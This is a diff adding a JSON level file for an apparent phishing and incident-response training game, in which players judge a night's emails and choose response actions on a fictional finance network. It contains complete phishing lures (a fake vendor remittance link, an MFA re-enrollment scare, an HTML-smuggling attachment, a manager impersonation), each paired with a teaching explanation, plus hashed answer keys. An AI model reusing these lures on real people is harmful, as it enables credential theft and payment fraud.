@@ -1,0 +1,3024 @@
+{
+ "night": 5,
+ "title": "Night 5: Full Incident",
+ "shiftDate": "2026-12-01",
+ "config": {
+  "shiftStartHour": 0,
+  "shiftEndHour": 6,
+  "msPerGameMinute": 1500,
+  "maxStrikes": 3,
+  "complaintDelayMinutes": 12,
+  "clockWarningsMinutesLeft": [
+   60,
+   15
+  ],
+  "resultRows": 200,
+  "maxPins": 15,
+  "xp": {
+   "emailRight": 50,
+   "emailWrong": -100,
+   "emailUnanswered": -50,
+   "waveBlocked": 100,
+   "waveSpread": -100,
+   "callRight": 100,
+   "callOk": 25,
+   "callWrong": -100,
+   "actionRight": 50,
+   "actionUnneeded": -25,
+   "actionWrong": -100,
+   "clueFound": 25,
+   "wrongPin": -10,
+   "correctAnswer": 100,
+   "wrongAnswer": -50,
+   "survived": 100,
+   "servicesAllUp": 100,
+   "serviceBroken": -50
+  },
+  "ranks": [
+   {
+    "name": "Intern",
+    "minPercent": 0
+   },
+   {
+    "name": "Tier 1 Analyst",
+    "minPercent": 40
+   },
+   {
+    "name": "Tier 2 Analyst",
+    "minPercent": 70
+   },
+   {
+    "name": "Night Shift Lead",
+    "minPercent": 90
+   }
+  ]
+ },
+ "briefing": {
+  "caseId": "KL-IR-2026-0050",
+  "console": "KL-IR war room: mail, shell, SIEM, response",
+  "priority": "Critical",
+  "from": "Rhea Vance, SOC Manager",
+  "paragraphs": [
+   "Monday's lockdown held. kl-rpt-01 was rebuilt in the afternoon, and 198.51.100.0/24 is still blocked.",
+   "Ten minutes before your shift, Noor's new detection rule fired: a VPN login on an accounts payable account from an address the VPN has never seen. Nobody has looked at it yet.",
+   "If it's them, they came in through a person this time, and that means it started in somebody's inbox. Trace it back to the first email, and stop whatever they set up before the day crew gets in.",
+   "You have the mail queue, a read-only shell on kl-fs-01 (the finance file server), the SIEM with mail, proxy, VPN, MFA and mailbox logs, and the response console. Response actions take effect at once.",
+   "The clock runs in real time: 6 hours in about {realMinutes} minutes. Three wrong calls and Kestrel is breached: a wrong verdict on an email, a response action that hurts the business, falling for a caller, or an attack that gets through. No hints."
+  ]
+ },
+ "net": {
+  "nodes": [
+   {
+    "id": "internet",
+    "label": "Internet",
+    "sub": "192.0.2.66",
+    "x": 70,
+    "y": 130,
+    "kind": "cloud"
+   },
+   {
+    "id": "mx",
+    "label": "kl-mx-01",
+    "sub": "mail gateway",
+    "x": 250,
+    "y": 44,
+    "kind": "server"
+   },
+   {
+    "id": "fw",
+    "label": "kl-fw-01",
+    "sub": "firewall",
+    "x": 250,
+    "y": 200,
+    "kind": "fw"
+   },
+   {
+    "id": "staff",
+    "label": "Staff inboxes",
+    "sub": "all-staff",
+    "x": 440,
+    "y": 44,
+    "kind": "staff"
+   },
+   {
+    "id": "vpn",
+    "label": "VPN",
+    "sub": "10.40.12.0/24",
+    "x": 440,
+    "y": 210,
+    "kind": "staff"
+   },
+   {
+    "id": "mbx",
+    "label": "kl-mail-01",
+    "sub": "mailboxes",
+    "x": 630,
+    "y": 44,
+    "kind": "server"
+   },
+   {
+    "id": "idp",
+    "label": "kl-idp-01",
+    "sub": "MFA",
+    "x": 630,
+    "y": 140,
+    "kind": "server"
+   },
+   {
+    "id": "fs",
+    "label": "kl-fs-01",
+    "sub": "finance share",
+    "x": 800,
+    "y": 210,
+    "kind": "server",
+    "target": true
+   },
+   {
+    "id": "bkp",
+    "label": "kl-bkp-01",
+    "sub": "backups",
+    "x": 940,
+    "y": 110,
+    "kind": "server"
+   }
+  ],
+  "links": [
+   [
+    "internet",
+    "mx"
+   ],
+   [
+    "internet",
+    "fw"
+   ],
+   [
+    "mx",
+    "staff"
+   ],
+   [
+    "mx",
+    "mbx"
+   ],
+   [
+    "staff",
+    "mbx"
+   ],
+   [
+    "fw",
+    "vpn"
+   ],
+   [
+    "vpn",
+    "idp"
+   ],
+   [
+    "vpn",
+    "fs"
+   ],
+   [
+    "fs",
+    "bkp"
+   ],
+   [
+    "mbx",
+    "idp"
+   ]
+  ],
+  "ambient": [
+   [
+    "internet",
+    "mx",
+    "staff"
+   ],
+   [
+    "staff",
+    "mbx"
+   ],
+   [
+    "internet",
+    "fw",
+    "vpn"
+   ],
+   [
+    "vpn",
+    "idp"
+   ],
+   [
+    "vpn",
+    "fs"
+   ],
+   [
+    "fs",
+    "bkp"
+   ]
+  ]
+ },
+ "emails": [
+  {
+   "id": "n5-m1",
+   "at": 0,
+   "forwardedBy": "Grace Liu, Accounts Payable",
+   "forwardNote": "Forwarding before I log off for the night. This came in on our old thread with Harbor Point, the one about invoice #2291. Tariq and Devon got it too. Tariq said the remittance page asked for his Kestrel login, which seemed strange to me. I didn't click anything.",
+   "from": {
+    "name": "Linda Marsh, Harbor Point Fuel Supply",
+    "address": "linda.marsh@harborpoint-fuel.co"
+   },
+   "to": "Grace Liu; Tariq Bell; Devon Price",
+   "received": "Mon 3:41 PM",
+   "subject": "RE: Updated bank details for invoice #2291",
+   "body": [
+    "Hi all,",
+    "Following up on Grace's note below. To save everyone a phone call, we've posted the signed remittance advice for #2291 on our vendor portal, so your team can confirm the account change there.",
+    "The portal uses your Kestrel sign-in. Please review it before Friday's payment run.",
+    "Thanks,\nLinda Marsh\nAccounts Receivable, Harbor Point Fuel Supply"
+   ],
+   "links": [
+    {
+     "text": "View remittance advice #2291",
+     "href": "https://harborpoint-fuel.co/remit/2291"
+    }
+   ],
+   "linkNote": "The remittance page sends you on to https://kestrel-sso.net/login, which asks for a Kestrel username and password.",
+   "quoted": [
+    {
+     "from": "Grace Liu <grace.liu@kestrel-logistics.com>",
+     "received": "Fri Nov 27, 9:12 AM",
+     "body": [
+      "Hi Linda, thanks for letting us know. Before we change any bank details, we'll call you on the number in our vendor file to confirm. Talk soon. Grace"
+     ]
+    },
+    {
+     "from": "Linda Marsh <linda.marsh@harborpointfuel.com>",
+     "received": "Fri Nov 27, 12:58 AM",
+     "body": [
+      "Please send payment for invoice #2291 ($48,612.50) to our new account instead of the account you have on file. Our office phones are being moved this week, so please just reply to confirm."
+     ]
+    }
+   ],
+   "attachments": [],
+   "explanation": "This is where tonight started. Friday's fake bank-change email (Night 1) had a Reply-To at harborpoint-fuel.co, so when Grace did the right thing and replied that she'd call, her reply went to the attacker. They used that real thread to come back three days later, from the lookalike domain, with a link instead of a bank account. The link led to a fake Kestrel sign-in page on kestrel-sso.net. Real vendors don't ask for your company password, and a reply inside a real thread can still be fake: check the sender's domain on every message, not just the first.",
+   "purgeNote": "Removed from Grace's, Tariq's, and Devon's mailboxes, so nobody can click it again in the morning.",
+   "verdictHash": "15c782d9d7dc92d41717b230bc671f698d4f0b76309462305755603dc4bb0ef1"
+  },
+  {
+   "id": "n5-m2",
+   "at": 0,
+   "forwardedBy": "Kestrel Identity (automatic alert to the SOC)",
+   "forwardNote": "",
+   "from": {
+    "name": "Kestrel Identity",
+    "address": "identity-alerts@kestrel-logistics.com"
+   },
+   "to": "soc@kestrel-logistics.com",
+   "received": "Mon 11:53 PM",
+   "subject": "ALERT: push approval limit exceeded (1 account)",
+   "body": [
+    "One account went over the push-approval limit in the last hour.",
+    "Account: tbell\nApp: Remote access (VPN)\nPush requests: over the hourly limit of 10",
+    "No action has been taken on the account. Review the sign-ins in the identity log.",
+    "Kestrel Identity · automated message · this mailbox isn't monitored"
+   ],
+   "links": [
+    {
+     "text": "Open the identity log",
+     "href": "https://idp.kestrel-logistics.com/admin/signins?user=tbell"
+    }
+   ],
+   "attachments": [],
+   "explanation": "A real alert from Kestrel's own identity system: the right domain, a link to Kestrel's own identity server, and it asks for nothing. It looks alarming because it is alarming. Scary isn't fake. A flood of MFA pushes is the signature of push fatigue: the attacker has the password and keeps asking until a tired person taps Approve.",
+   "verdictHash": "cf11dc9ad53327da4e20e65e7698df48ab28854bb855786c4a9cb82587e7ccb6"
+  },
+  {
+   "id": "n5-m3",
+   "at": 25,
+   "forwardedBy": "Devon Price, Accounts Payable",
+   "forwardNote": "Got this on my phone just now. Is this real? After the Harbor Point thing today I don't trust anything.",
+   "from": {
+    "name": "Kestrel IT Service Desk",
+    "address": "servicedesk@kestrel-logistics.net"
+   },
+   "to": "Devon Price",
+   "received": "12:21 AM",
+   "subject": "Action required tonight: re-enroll your MFA",
+   "body": [
+    "Hi Devon,",
+    "Because of suspicious activity on the finance team's accounts tonight, every finance user must re-enroll their sign-in approvals before 6:00 AM.",
+    "Accounts that aren't re-enrolled by 6:00 AM will be locked, and you'll miss the morning payment run.",
+    "Kestrel IT Service Desk · ext. 4400"
+   ],
+   "links": [
+    {
+     "text": "Re-enroll now",
+     "href": "https://kestrel-logistics.net/mfa/enroll"
+    }
+   ],
+   "attachments": [],
+   "explanation": "Phishing that rides on the real incident. Kestrel's domain is kestrel-logistics.com; this is .net, one of the lookalikes Night 4 said to report. The attacker knows the finance team is spooked tonight and uses that fear: a deadline, a threat of lockout, and a link to 're-enroll' that would hand over Devon's MFA too. Real IT doesn't fix a security incident by emailing a link at midnight.",
+   "verdictHash": "710f72a362c7086a9acbe23f33c85ce0f930328c69af20a24e875ed81af1ee3a"
+  },
+  {
+   "id": "n5-m4",
+   "at": 65,
+   "forwardedBy": "Grace Liu, Accounts Payable (from her phone)",
+   "forwardNote": "Owen never emails this late. After today I'm checking everything. Is this one okay to open in the morning?",
+   "from": {
+    "name": "Owen Hale, Finance Manager",
+    "address": "owen.hale@kestrel-logistics.com"
+   },
+   "to": "Grace Liu",
+   "received": "1:02 AM",
+   "subject": "Payroll summary for Friday",
+   "body": [
+    "Grace,",
+    "Quarter close kept me up, so I finished the payroll summary tonight. Same file as every week, no changes to anyone's bank details. Please check it against last week's in the morning and I'll approve the run at 7.",
+    "Owen"
+   ],
+   "links": [],
+   "attachments": [
+    {
+     "displayName": "payroll_summary_1204.xlsx",
+     "fileName": "payroll_summary_1204.xlsx",
+     "fileType": "Excel workbook (no macros)",
+     "size": "41 KB"
+    }
+   ],
+   "explanation": "Legitimate. Owen's real internal address, a plain spreadsheet with no macros, no links, and nothing asked of Grace except her normal weekly check. He even says the bank details haven't changed. Odd timing alone doesn't make an email fake: quarter close keeps finance up late. Reporting this would have pulled payroll out of Grace's inbox the morning it's due.",
+   "verdictHash": "be710d9404baff9dc8cac6f26b38062a122e49c753ab6d76d33eed9acfc375ca"
+  },
+  {
+   "id": "n5-m5",
+   "at": 100,
+   "forwardedBy": "AP shared mailbox (rule: vendor security notices go to the SOC)",
+   "forwardNote": "",
+   "from": {
+    "name": "Harbor Point Fuel Supply, Security",
+    "address": "security@harborpointfuel.com"
+   },
+   "to": "ap@kestrel-logistics.com",
+   "received": "1:38 AM",
+   "subject": "Warning: someone is impersonating Harbor Point",
+   "body": [
+    "To our customers,",
+    "Someone has registered harborpoint-fuel.co and is emailing our customers about invoices and bank changes. It is not us.",
+    "We have not changed our bank details. Please don't click links in any message from that domain, and don't enter any password on a page it sends you to.",
+    "If you're unsure about a message from us, call your account manager on the number you already have.",
+    "Harbor Point Fuel Supply · Security Team"
+   ],
+   "links": [],
+   "attachments": [],
+   "explanation": "Legitimate, even though it's from a vendor in the middle of the night and talks about bank details. It comes from Harbor Point's real domain (harborpointfuel.com, no hyphen), has no links or attachments, and asks you to do nothing except not click and call a number you already have. That's what a real warning sounds like. It also tells you which domain to block.",
+   "verdictHash": "d8096ed9e452a69c3df49fdf174f4369ffc107958e899544cf476fdc1cd1e38c"
+  },
+  {
+   "id": "n5-m6",
+   "at": 140,
+   "forwardedBy": "Devon Price, Accounts Payable",
+   "forwardNote": "Can't sleep. This one has an attachment, I didn't open it. Do we even use SignFlow?",
+   "from": {
+    "name": "SignFlow Notifications",
+    "address": "notify@signflow-docs.com"
+   },
+   "to": "Devon Price",
+   "received": "2:16 AM",
+   "subject": "Completed: Harbor Point MSA renewal (signature confirmation)",
+   "body": [
+    "All parties have signed: Harbor Point Fuel Supply master services agreement, renewal 2027.",
+    "Open the attached copy to confirm your signature. You'll be asked to sign in to view it.",
+    "SignFlow · secure document delivery"
+   ],
+   "links": [],
+   "attachments": [
+    {
+     "displayName": "HarborPoint_MSA_Signed.pdf",
+     "fileName": "HarborPoint_MSA_Signed.pdf.html",
+     "fileType": "HTML page (opens in a web browser)",
+     "size": "6 KB"
+    }
+   ],
+   "explanation": "Phishing. Devon never signed anything, Kestrel doesn't use this service, and the 'PDF' is really an HTML page that opens in a browser and asks you to sign in. That trick is called HTML smuggling: a web page arrives as an attachment, so the link never passes the mail gateway's link checks. It reuses the Harbor Point name because the attacker knows it's on everyone's mind.",
+   "verdictHash": "4ddf56674d306dbd9804e7dfd130cb163c4bfb32f8c6e083c3c8e916a4044307"
+  },
+  {
+   "id": "n5-m7",
+   "at": 195,
+   "forwardedBy": "",
+   "forwardNote": "",
+   "from": {
+    "name": "Rhea Vance",
+    "address": "rhea.vance.home@quickpost-mail.com"
+   },
+   "to": "soc@kestrel-logistics.com",
+   "received": "3:14 AM",
+   "subject": "favor before the day crew",
+   "body": [
+    "hey, on my phone, can't get on the vpn from here.",
+    "can you pause Noor's new detection rules until 6? they're paging me every two minutes and I need to sleep before the exec meeting.",
+    "don't call, kids are asleep. thanks\nR"
+   ],
+   "links": [],
+   "attachments": [],
+   "explanation": "Phishing, aimed at you. It's Rhea's name on a free mail address, and it asks you to switch off the one detection rule that caught the attacker tonight, with a reason not to call. That's the attacker trying to make the rest of the night quiet. Rhea uses her Kestrel address, and she has already told you she's awake. Any request to turn off security controls gets checked by phone, whoever it seems to be from.",
+   "verdictHash": "66e5719b87812e3df3492f4353038d58f9e747485fb750eea43df3a3d5cd95e8"
+  },
+  {
+   "id": "n5-m8",
+   "at": 270,
+   "forwardedBy": "",
+   "forwardNote": "",
+   "from": {
+    "name": "Kestrel Security Team",
+    "address": "security@kestrel-logistics.com"
+   },
+   "to": "all-staff@kestrel-logistics.com",
+   "received": "4:30 AM (scheduled send)",
+   "subject": "Reminder: ransomware tabletop exercise on Thursday",
+   "body": [
+    "This Thursday at 10 AM, managers from finance, dispatch, and IT will walk through a pretend ransomware attack with the security team. No systems are touched; it's a conversation in conference room 3B.",
+    "The agenda is on the intranet. Nothing to do before then.",
+    "Kestrel Security Team"
+   ],
+   "links": [
+    {
+     "text": "Tabletop agenda",
+     "href": "https://intranet.kestrel-logistics.com/security/tabletop"
+    }
+   ],
+   "attachments": [],
+   "explanation": "Legitimate: the real security team address, a link to Kestrel's own intranet, and nothing to click, sign, or pay. It was scheduled days ago, which is why it lands at 4:30 AM. After a night like this, the word 'ransomware' in a subject line is scary, but scary isn't fake.",
+   "verdictHash": "cc9b5a66f75771ce7505fba8a76ad44f69024724b6034cee1f83674c0a1fec59"
+  }
+ ],
+ "directory": {
+  "users": [
+   {
+    "id": "tbell",
+    "name": "Tariq Bell",
+    "title": "Accounts Payable"
+   },
+   {
+    "id": "dprice",
+    "name": "Devon Price",
+    "title": "Accounts Payable"
+   },
+   {
+    "id": "gliu",
+    "name": "Grace Liu",
+    "title": "Accounts Payable lead"
+   },
+   {
+    "id": "ohale",
+    "name": "Owen Hale",
+    "title": "Finance Manager"
+   },
+   {
+    "id": "rvance",
+    "name": "Rhea Vance",
+    "title": "SOC Manager"
+   },
+   {
+    "id": "nhaddad",
+    "name": "Noor Haddad",
+    "title": "Detection Engineer"
+   },
+   {
+    "id": "svc-backup",
+    "name": "svc-backup",
+    "title": "Backup service account"
+   }
+  ],
+  "hosts": [
+   {
+    "id": "kl-fs-01",
+    "note": "Finance file server (10.40.30.20)"
+   },
+   {
+    "id": "kl-lt-0418",
+    "note": "Tariq Bell's laptop"
+   },
+   {
+    "id": "kl-mx-01",
+    "note": "Mail gateway"
+   },
+   {
+    "id": "kl-dns-01",
+    "note": "ns1, the internal DNS resolver"
+   },
+   {
+    "id": "kl-bkp-01",
+    "note": "Backup server"
+   },
+   {
+    "id": "kl-rpt-01",
+    "note": "Dispatch reporting server (rebuilt Monday)"
+   }
+  ],
+  "domains": [
+   "harborpoint-fuel.co",
+   "harborpointfuel.com",
+   "kestrel-sso.net",
+   "kestrel-logistics.net",
+   "kestrel-logistics.com",
+   "signflow-docs.com",
+   "quickpost-mail.com"
+  ],
+  "quarantineHost": "kl-fs-01"
+ },
+ "actions": {
+  "right": [
+   "2dda9dbafc96e7d409cdfec1258e0f39f1203046b46d771ae5dffa04da88d576",
+   "4bf38ec7db555c1d7b7f174b7c61a1a1804d720a7c679ec3bb44d3c623cc13e1",
+   "78988b25bd14431b3f027c285fa0399ddec4a03398a4bf3133fa3f2a0386a4e7",
+   "ad8cc1c8cb96ff59200c36a2044cb7e8147ff5e8e3164f8b815d0e005054ea8a",
+   "ebdd2fba42615af0a48ff66d1618b81042c180d1b91d3c6381545f4f2377b0af",
+   "939e64c1be94106d1d1d17bd73dcb870edf21dca356dac27f0b90cd16f160247",
+   "0d88f5c10b76a40e44e097649f759795ade0bd11126e173f5a8036234f5392ee",
+   "cacfd74658477f6d7a71066542db8cea4338e44a93ee4dded3583beb2046e1a8"
+  ],
+  "ok": [
+   "7e5df9ba217b74e28cebfc8f4c07c8755b73f5a0a9ae6e44cf6727e16a24399d",
+   "9b6f7cda9d105eac7a0c0b1a144fb8fe6841b5790538fb5278b14df2aa682afa",
+   "6b1653ee5cda2d9fb3525dcbe0173765b4b0d7df679d569cdea0f49b9da54421",
+   "8d4125a7ad8e362224bd94de9972d2f3c9c0d78ab8a3ba6cc155c5576def2309",
+   "37f06e683b5c4651d202821ebb12ce8809328601e90cfc4b66db5b962330e290",
+   "aab5ab2d8e9fa521af05cce444cb001873fe7c7774ff8d7566855bfbe0cbb2fe"
+  ],
+  "unneeded": [
+   "487efc4816d1f442d33ce468bc57165d0769446c707bef10512c2cdd4d237f81",
+   "0ab00b3b52c61e6304ac248c3ae73139b3d39c7007d6d762b3535f5ab790028b",
+   "19fd64af1f447cf62915fccd7e8ab89a96577f4eaad508dac3cea6cdc9d81261",
+   "3c17465bb989f70da33b5ce4020a3551250c35d8b764d6e877c335e62891a25c",
+   "6c21569e7eadad13f8bfc13f24c1b14991532ce4811344ba1eaa9e3280097048"
+  ],
+  "wrong": [
+   "f521bd7b924e9736ff109618c5920592b14efc7a54fb3cc65acd37107d05c3ab",
+   "9879f3a01836caee66ef370990e6c2291e6574058e7918a9cb36d1a806a7b17a",
+   "406dc5180db34f878954a5e809d2998756570f178142fe1ad0dd0f02805e52f9",
+   "a245c9484d696d2866ec5425e82c903deda3aae280fdb14df586ac90194be617",
+   "b194e1ac8a84bee93936693b373f9025e35843a4fd624bed66f75bfec8949df8",
+   "8c94a55e79e07d455a0c83c750185f2275937d60bcc5c103820aee52503d1b21",
+   "f3f03b8600c3766a3ebc969c599ca9cd8090464bdee692226302ad5075964251",
+   "b6d0e0ae361976aa5afb55577edb3255b9a87704aba9e81f4f6ae46f5bc431f6",
+   "33819a00fed90a842edbbcee65f79df8a651e688d2cd2e3de7b78ca71dc2a0e0"
+  ],
+  "rightGroups": [
+   [
+    "2dda9dbafc96e7d409cdfec1258e0f39f1203046b46d771ae5dffa04da88d576"
+   ],
+   [
+    "4bf38ec7db555c1d7b7f174b7c61a1a1804d720a7c679ec3bb44d3c623cc13e1"
+   ],
+   [
+    "78988b25bd14431b3f027c285fa0399ddec4a03398a4bf3133fa3f2a0386a4e7"
+   ],
+   [
+    "ad8cc1c8cb96ff59200c36a2044cb7e8147ff5e8e3164f8b815d0e005054ea8a",
+    "ebdd2fba42615af0a48ff66d1618b81042c180d1b91d3c6381545f4f2377b0af"
+   ],
+   [
+    "939e64c1be94106d1d1d17bd73dcb870edf21dca356dac27f0b90cd16f160247"
+   ],
+   [
+    "0d88f5c10b76a40e44e097649f759795ade0bd11126e173f5a8036234f5392ee"
+   ],
+   [
+    "cacfd74658477f6d7a71066542db8cea4338e44a93ee4dded3583beb2046e1a8"
+   ]
+  ],
+  "feedback": {
+   "2dda9dbafc96e7d409cdfec1258e0f39f1203046b46d771ae5dffa04da88d576": "tbell can't sign in anywhere now: VPN, mail, or the file server. Sessions that are already open stay open until you end them.",
+   "4bf38ec7db555c1d7b7f174b7c61a1a1804d720a7c679ec3bb44d3c623cc13e1": "Ended 1 VPN session for tbell: connected from 192.0.2.66 since Mon 11:52 PM. Whoever was on it is off the network.",
+   "78988b25bd14431b3f027c285fa0399ddec4a03398a4bf3133fa3f2a0386a4e7": "Removed 1 mailbox rule from tbell: \"Inv-Sync\", which forwarded every message to remit.desk@hp-remittance.net.",
+   "ad8cc1c8cb96ff59200c36a2044cb7e8147ff5e8e3164f8b815d0e005054ea8a": "kl-fs-01's agent moved kcrypt into quarantine. The cron entry still points at it, but there's nothing left to run.",
+   "ebdd2fba42615af0a48ff66d1618b81042c180d1b91d3c6381545f4f2377b0af": "kl-fs-01's agent moved /var/tmp/.kfc and everything in it (kcrypt and a ransom note) into quarantine.",
+   "939e64c1be94106d1d1d17bd73dcb870edf21dca356dac27f0b90cd16f160247": "The mail gateway now rejects mail from harborpoint-fuel.co, and the proxy blocks its web pages.",
+   "0d88f5c10b76a40e44e097649f759795ade0bd11126e173f5a8036234f5392ee": "The proxy now blocks kestrel-sso.net and the mail gateway strips links to it. The fake sign-in page is unreachable from inside Kestrel.",
+   "cacfd74658477f6d7a71066542db8cea4338e44a93ee4dded3583beb2046e1a8": "Removed the message from Grace's, Tariq's, and Devon's mailboxes.",
+   "7e5df9ba217b74e28cebfc8f4c07c8755b73f5a0a9ae6e44cf6727e16a24399d": "kl-fs-01 is in the quarantine network. Nothing can reach it, including finance's 7 AM payment run. Isolation stops spread, but it doesn't remove anything that's already on the server.",
+   "9b6f7cda9d105eac7a0c0b1a144fb8fe6841b5790538fb5278b14df2aa682afa": "Blocked. That's one of the lookalike domains from Night 4, so it's good hygiene, though it isn't part of tonight's attack chain.",
+   "6b1653ee5cda2d9fb3525dcbe0173765b4b0d7df679d569cdea0f49b9da54421": "Blocked. Devon's fake signature email can't call home now.",
+   "8d4125a7ad8e362224bd94de9972d2f3c9c0d78ab8a3ba6cc155c5576def2309": "Removed the fake re-enroll email from Devon's mailbox.",
+   "37f06e683b5c4651d202821ebb12ce8809328601e90cfc4b66db5b962330e290": "Removed the fake signature email from Devon's mailbox.",
+   "aab5ab2d8e9fa521af05cce444cb001873fe7c7774ff8d7566855bfbe0cbb2fe": "Removed the fake Rhea email from the SOC queue's mailbox.",
+   "487efc4816d1f442d33ce468bc57165d0769446c707bef10512c2cdd4d237f81": "Devon is locked out. The proxy log shows Devon opened the page but never sent a password, so this was more than the evidence called for. Devon can't do the payment run in the morning.",
+   "0ab00b3b52c61e6304ac248c3ae73139b3d39c7007d6d762b3535f5ab790028b": "Grace is locked out. Grace never clicked the link; she's the one who reported it. Finance loses its AP lead for the morning.",
+   "19fd64af1f447cf62915fccd7e8ab89a96577f4eaad508dac3cea6cdc9d81261": "Tariq's laptop is in the quarantine network. Nothing ran on it: the attacker has his password, not his laptop. This one didn't hurt, but it didn't help.",
+   "3c17465bb989f70da33b5ce4020a3551250c35d8b764d6e877c335e62891a25c": "kl-rpt-01 is isolated. It was rebuilt on Monday and has nothing to do with tonight. Dispatch loses its morning reports.",
+   "6c21569e7eadad13f8bfc13f24c1b14991532ce4811344ba1eaa9e3280097048": "Blocked a whole free mail provider. Plenty of customers and drivers email Kestrel from quickpost-mail.com. Block the sender, not the service.",
+   "f521bd7b924e9736ff109618c5920592b14efc7a54fb3cc65acd37107d05c3ab": "Owen is locked out, and Owen approves payroll at 7 AM. Nothing in tonight's evidence points at his account.",
+   "9879f3a01836caee66ef370990e6c2291e6574058e7918a9cb36d1a806a7b17a": "You locked out your own manager. Nothing points at Rhea's account; the fake Rhea email came from a free mail address, not her Kestrel account.",
+   "406dc5180db34f878954a5e809d2998756570f178142fe1ad0dd0f02805e52f9": "You locked out the detection engineer whose rule caught the attacker. Nothing points at Noor's account.",
+   "a245c9484d696d2866ec5425e82c903deda3aae280fdb14df586ac90194be617": "Tonight's backups just failed. svc-backup isn't part of the attack, and without fresh backups a ransomware hit has nothing to restore from.",
+   "b194e1ac8a84bee93936693b373f9025e35843a4fd624bed66f75bfec8949df8": "You isolated the mail gateway. All of Kestrel's email just stopped, in and out.",
+   "8c94a55e79e07d455a0c83c750185f2275937d60bcc5c103820aee52503d1b21": "You isolated ns1. Nothing inside Kestrel can look up a name now: no web, no mail, no VPN for anyone new.",
+   "f3f03b8600c3766a3ebc969c599ca9cd8090464bdee692226302ad5075964251": "You cut off the backup server. Tonight's backups will fail, and backups are what you restore from after ransomware.",
+   "b6d0e0ae361976aa5afb55577edb3255b9a87704aba9e81f4f6ae46f5bc431f6": "You blocked the real Harbor Point. Their genuine warning email and their invoices bounce now, and AP can't reach their real portal.",
+   "33819a00fed90a842edbbcee65f79df8a651e688d2cd2e3de7b78ca71dc2a0e0": "You blocked Kestrel's own domain. Every internal email in the company now bounces."
+  }
+ },
+ "firewall": {
+  "cards": [
+   {
+    "id": "web-in",
+    "name": "web-in",
+    "note": "Customers reach the dispatch portal.",
+    "action": "allow",
+    "src": "any",
+    "dst": "10.40.10.10",
+    "proto": "tcp",
+    "port": 443
+   },
+   {
+    "id": "vpn-in",
+    "name": "vpn-in",
+    "note": "Staff and drivers reach the VPN gateway from home.",
+    "action": "allow",
+    "src": "any",
+    "dst": "10.40.12.1",
+    "proto": "udp",
+    "port": 443
+   },
+   {
+    "id": "block-n4",
+    "name": "block-198-51-100",
+    "note": "Night 4: Rhea's block of the old attacker range.",
+    "action": "deny",
+    "src": "198.51.100.0/24",
+    "dst": "any",
+    "proto": "any",
+    "port": "any"
+   },
+   {
+    "id": "block-66",
+    "name": "block-192-0-2-66",
+    "note": "Drop everything from one address.",
+    "action": "deny",
+    "src": "192.0.2.66",
+    "dst": "any",
+    "proto": "any",
+    "port": "any"
+   },
+   {
+    "id": "block-192",
+    "name": "block-192-0-2-0-24",
+    "note": "Drop everything from the whole 192.0.2.x range.",
+    "action": "deny",
+    "src": "192.0.2.0/24",
+    "dst": "any",
+    "proto": "any",
+    "port": "any"
+   },
+   {
+    "id": "vpn-off",
+    "name": "vpn-off",
+    "note": "Shut the VPN gateway to the internet.",
+    "action": "deny",
+    "src": "any",
+    "dst": "10.40.12.1",
+    "proto": "udp",
+    "port": 443
+   },
+   {
+    "id": "allow-any",
+    "name": "allow-any-in",
+    "note": "Temporary: let everything in while we troubleshoot.",
+    "action": "allow",
+    "src": "any",
+    "dst": "any",
+    "proto": "any",
+    "port": "any"
+   }
+  ],
+  "start": [
+   "web-in",
+   "vpn-in",
+   "block-n4"
+  ],
+  "flows": [
+   {
+    "id": "b-web",
+    "kind": "business",
+    "label": "Customers reach the dispatch portal",
+    "src": "192.0.2.80",
+    "dst": "10.40.10.10",
+    "proto": "tcp",
+    "port": 443,
+    "expect": "allow",
+    "owner": "Dispatch web team",
+    "complaint": "Customers in the 192.0.2 range say the dispatch portal won't load. Did the firewall change?"
+   },
+   {
+    "id": "b-vpn",
+    "kind": "business",
+    "label": "Drivers' lead signs in to the VPN from home",
+    "src": "203.0.113.88",
+    "dst": "10.40.12.1",
+    "proto": "udp",
+    "port": 443,
+    "expect": "allow",
+    "owner": "Marco Diaz, Driver Lead",
+    "complaint": "VPN won't connect from home. I need it to send the 5 AM route sheets."
+   },
+   {
+    "id": "t-vpn",
+    "kind": "threat",
+    "label": "Attacker's address reaches the VPN gateway",
+    "src": "192.0.2.66",
+    "dst": "10.40.12.1",
+    "proto": "udp",
+    "port": 443,
+    "expect": "deny"
+   },
+   {
+    "id": "t-web-scan",
+    "kind": "threat",
+    "label": "Attacker's address scans the server network",
+    "src": "192.0.2.66",
+    "dst": "10.40.30.20",
+    "proto": "tcp",
+    "port": 445,
+    "expect": "deny"
+   }
+  ]
+ },
+ "services": [
+  {
+   "id": "s-fs",
+   "label": "Finance share for the 7 AM payment run",
+   "owner": "Owen Hale, Finance",
+   "complaint": "Finance share is unreachable. If kl-fs-01 is down at 7, payroll and vendor payments don't go out.",
+   "brokenBy": [
+    "7e5df9ba217b74e28cebfc8f4c07c8755b73f5a0a9ae6e44cf6727e16a24399d"
+   ]
+  },
+  {
+   "id": "s-mail",
+   "label": "Company email",
+   "owner": "IT Operations",
+   "complaint": "Mail queues are backing up company-wide. Nothing is leaving kl-mx-01.",
+   "brokenBy": [
+    "b194e1ac8a84bee93936693b373f9025e35843a4fd624bed66f75bfec8949df8",
+    "33819a00fed90a842edbbcee65f79df8a651e688d2cd2e3de7b78ca71dc2a0e0"
+   ]
+  },
+  {
+   "id": "s-dns",
+   "label": "Name lookups (ns1)",
+   "owner": "IT Operations",
+   "complaint": "Nothing resolves. Every app in dispatch is throwing errors.",
+   "brokenBy": [
+    "8c94a55e79e07d455a0c83c750185f2275937d60bcc5c103820aee52503d1b21"
+   ]
+  },
+  {
+   "id": "s-bkp",
+   "label": "Nightly backups",
+   "owner": "IT Operations",
+   "complaint": "The 3 AM backup job failed on every server.",
+   "brokenBy": [
+    "f3f03b8600c3766a3ebc969c599ca9cd8090464bdee692226302ad5075964251",
+    "a245c9484d696d2866ec5425e82c903deda3aae280fdb14df586ac90194be617"
+   ]
+  },
+  {
+   "id": "s-vendor",
+   "label": "Mail and payments with the real Harbor Point",
+   "owner": "Grace Liu, Accounts Payable",
+   "complaint": "Harbor Point says our mail to them is bouncing.",
+   "brokenBy": [
+    "b6d0e0ae361976aa5afb55577edb3255b9a87704aba9e81f4f6ae46f5bc431f6"
+   ]
+  },
+  {
+   "id": "s-payroll",
+   "label": "Payroll approval at 7 AM",
+   "owner": "Owen Hale, Finance",
+   "complaint": "I can't sign in. I approve payroll at 7.",
+   "brokenBy": [
+    "f521bd7b924e9736ff109618c5920592b14efc7a54fb3cc65acd37107d05c3ab"
+   ]
+  },
+  {
+   "id": "s-ap",
